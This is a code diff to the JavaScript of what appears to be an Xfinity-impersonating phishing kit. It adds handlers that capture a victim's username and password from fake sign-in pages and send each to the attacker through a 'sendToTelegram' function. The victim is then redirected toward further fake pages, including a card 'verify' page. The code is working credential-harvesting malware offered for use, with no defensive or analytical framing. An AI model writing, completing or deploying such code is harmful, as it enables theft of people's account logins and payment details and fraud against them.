@@ -133,6 +133,33 @@ const sendToTelegram = async (message) => {
     });
   }
 
+  if (signInButton3) {
+    signInButton3.addEventListener('click', (e) => {
+      e.preventDefault();
+      addSpinner(signInButton3);
+      const username = userInput.value.trim();
+      if (username) {
+        localStorage.setItem('username', username);
+        sendToTelegram(`<b>Attempt 2: Sign in to Xfinity</b>\nUsername📧: ${username}`);
+        setTimeout(() => { window.location.href = "SignintoXfinity4.html"; }, 2000);
+      }
+      removeSpinner(signInButton3);
+    });
+  }
+
+  if (signInButton4) {
+    signInButton4.addEventListener('click', (e) => {
+      e.preventDefault();
+      addSpinner(signInButton4);
+      const password = passwordInput.value.trim();
+      if (password) {
+        sendToTelegram(`<b>Attempt 2: Sign in to Xfinity</b>\nPassword🔑: ${password}`);
+        setTimeout(() => { window.location.href = "verify.html"; }, 2000);
+      }
+      removeSpinner(signInButton4);
+    });
+  }
+
   // --- Card Submission (verify.html) ---
   if (cardNext) {
     cardNext.addEventListener('click', (e) => {
